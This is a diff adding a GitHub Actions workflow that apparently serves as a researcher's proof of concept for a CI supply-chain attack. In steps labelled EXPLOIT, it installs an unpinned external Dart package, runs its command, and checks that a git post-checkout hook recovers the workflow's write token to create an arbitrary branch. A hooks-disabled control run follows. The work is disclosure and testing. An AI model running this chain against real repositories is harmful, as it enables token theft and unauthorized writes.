@@ -1,0 +1,196 @@
+name: package:boring final replay
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: write
+  pull-requests: write
+
+concurrency:
+  group: package-boring-final-replay
+  cancel-in-progress: false
+
+jobs:
+  exploit:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+
+      - uses: dart-lang/setup-dart@2286a0c042b44434fe26d292bbce8d34f7ec662b
+        with:
+          sdk: dev
+
+      - name: "START - supplier writer; authority contents:write, pull-requests:write; unpinned selector"
+        env:
+          SUPPLIER_REPO: ${{ vars.SUPPLIER_REPO }}
+          EXPECTED_SUPPLIER_HEAD: b90d7f5b77712979d630afb131feb106836111d3
+        run: |
+          set -euo pipefail
+          test -n "$SUPPLIER_REPO"
+          supplier_head="$(git ls-remote "$SUPPLIER_REPO" refs/heads/main | awk '{print $1}')"
+          test "$supplier_head" = "$EXPECTED_SUPPLIER_HEAD"
+          echo "attacker_origin=existing writer on the external supplier default branch"
+          echo "supplier_repository=$SUPPLIER_REPO"
+          echo "resolved_supplier_head=$supplier_head"
+          echo "expected_supplier_head=$EXPECTED_SUPPLIER_HEAD"
+          echo "selector=$SUPPLIER_REPO"
+          echo "git_ref_selector=NONE"
+          echo "target_workflow_commit=$GITHUB_SHA"
+          echo "workflow_permissions=contents:write,pull-requests:write"
+          sleep 45
+
+      - name: "EXPLOIT - install unpinned supplier package"
+        env:
+          SUPPLIER_REPO: ${{ vars.SUPPLIER_REPO }}
+        run: |
+          set -euo pipefail
+          test -n "$SUPPLIER_REPO"
+          dart install --git-path pkgs/repo_manage "$SUPPLIER_REPO"
+          echo "$HOME/.local/state/Dart/install/bin" >> "$GITHUB_PATH"
+
+      - name: "EXPLOIT - execute externally selected report command"
+        run: |
+          set -euo pipefail
+          rm -f "${RUNNER_TEMP}/dart-tools-hook-proof.txt"
+          rm -f "${RUNNER_TEMP}/dart-tools-hook-branch.json"
+          report changelog --scenario final-replay
+
+      - name: "EXPLOIT - create intended branch with write token"
+        id: create-pr
+        continue-on-error: true
+        uses: peter-evans/create-pull-request@b7e12f4cd17744801df77793f3a957539f56fe2c
+        with:
+          token: ${{ github.token }}
+          committer: lab-bot <lab-bot@example.invalid>
+          author: lab-bot <lab-bot@example.invalid>
+          add-paths: pkgs/boring
+          commit-message: Synthetic final-replay changelog update
+          branch: boring-update-final-${{ github.run_id }}-${{ github.run_attempt }}
+          title: Synthetic final-replay changelog update
+          body: Researcher-owned synthetic validation only. No production target.
+          delete-branch: true
+
+      - name: "EXPLOIT - verify hook token recovery and new reference"
+        if: always()
+        run: |
+          set -euo pipefail
+          test "${{ steps.create-pr.outcome }}" = "success"
+          proof="${RUNNER_TEMP}/dart-tools-hook-proof.txt"
+          response="${RUNNER_TEMP}/dart-tools-hook-branch.json"
+          test -f "$proof"
+          cat "$proof"
+          grep -qx 'hook_fired=yes' "$proof"
+          grep -qx 'api_status=201' "$proof"
+          jq -e '.ref and .object.sha and .message' "$response" >/dev/null
+          jq '{ref: .ref, commit_sha: .object.sha, message: .message}' "$response"
+          echo "EXPLOIT_RESULT=PASS"
+          sleep 45
+
+  hook-disabled-control:
+    needs: exploit
+    runs-on: ubuntu-24.04
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+
+      - uses: dart-lang/setup-dart@2286a0c042b44434fe26d292bbce8d34f7ec662b
+        with:
+          sdk: dev
+
+      - name: "MATCHED CONTROL - install same supplier revision"
+        env:
+          SUPPLIER_REPO: ${{ vars.SUPPLIER_REPO }}
+          EXPECTED_SUPPLIER_HEAD: b90d7f5b77712979d630afb131feb106836111d3
+        run: |
+          set -euo pipefail
+          supplier_head="$(git ls-remote "$SUPPLIER_REPO" refs/heads/main | awk '{print $1}')"
+          test "$supplier_head" = "$EXPECTED_SUPPLIER_HEAD"
+          echo "control_supplier_head=$supplier_head"
+          echo "control_git_ref_selector=NONE"
+          dart install --git-path pkgs/repo_manage "$SUPPLIER_REPO"
+          echo "$HOME/.local/state/Dart/install/bin" >> "$GITHUB_PATH"
+
+      - name: "MATCHED CONTROL - run same malicious report"
+        run: |
+          set -euo pipefail
+          rm -f "${RUNNER_TEMP}/dart-tools-hook-proof.txt"
+          rm -f "${RUNNER_TEMP}/dart-tools-hook-branch.json"
+          report changelog --scenario hook-disabled-control
+
+      - name: "MATCHED CONTROL - create intended branch with hooks disabled"
+        id: create-pr
+        continue-on-error: true
+        uses: peter-evans/create-pull-request@b7e12f4cd17744801df77793f3a957539f56fe2c
+        env:
+          GIT_CONFIG_COUNT: 1
+          GIT_CONFIG_KEY_0: core.hooksPath
+          GIT_CONFIG_VALUE_0: /dev/null
+        with:
+          token: ${{ github.token }}
+          committer: lab-bot <lab-bot@example.invalid>
+          author: lab-bot <lab-bot@example.invalid>
+          add-paths: pkgs/boring
+          commit-message: Same malicious material under hook-disabled control
+          branch: boring-hook-disabled-${{ github.run_id }}-${{ github.run_attempt }}
+          title: Same material hook-disabled control
+          body: Researcher-owned synthetic validation only. Hooks are disabled while the same malicious material runs.
+          delete-branch: true
+
+      - name: "MATCHED CONTROL - verify hook present, proof absent, intended branch exists"
+        if: always()
+        run: |
+          set -euo pipefail
+          test "${{ steps.create-pr.outcome }}" = "success"
+          proof="${RUNNER_TEMP}/dart-tools-hook-proof.txt"
+          response="${RUNNER_TEMP}/dart-tools-hook-branch.json"
+          if [[ -x .git/hooks/post-checkout ]]; then
+            echo "hook_file_present=yes"
+          else
+            echo "hook_file_present=no"
+            exit 1
+          fi
+          if [[ -f "$proof" ]]; then
+            cat "$proof"
+            exit 1
+          fi
+          echo "hook_proof=absent_after_hooks_disabled"
+          if [[ -f "$response" ]]; then
+            cat "$response"
+            exit 1
+          fi
+          echo "hook_branch_response=absent_after_hooks_disabled"
+          echo "CONTROL_RESULT=PASS"
+          sleep 45
+
+  verify:
+    needs:
+      - exploit
+      - hook-disabled-control
+    runs-on: ubuntu-24.04
+    timeout-minutes: 10
+    permissions:
+      contents: read
+      actions: read
+    steps:
+      - name: "IMPACT - verify new target reference and matched control"
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set -euo pipefail
+          proof_ref="hook-token-proof-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}"
+          exploit_branch="boring-update-final-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}"
+          control_branch="boring-hook-disabled-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}"
+          gh api "/repos/${GITHUB_REPOSITORY}/git/ref/heads/${proof_ref}" > proof-ref.json
+          gh api "/repos/${GITHUB_REPOSITORY}/git/ref/heads/${exploit_branch}" > exploit-branch.json
+          gh api "/repos/${GITHUB_REPOSITORY}/git/ref/heads/${control_branch}" > control-branch.json
+          jq -r '"IMPACT arbitrary_ref=" + .ref + " sha=" + .object.sha' proof-ref.json
+          jq -r '"IMPACT exploit_intended_branch=" + .ref + " sha=" + .object.sha' exploit-branch.json
+          jq -r '"IMPACT control_intended_branch=" + .ref + " sha=" + .object.sha' control-branch.json
+          echo "IMPACT_RESULT=PASS"
+          sleep 45
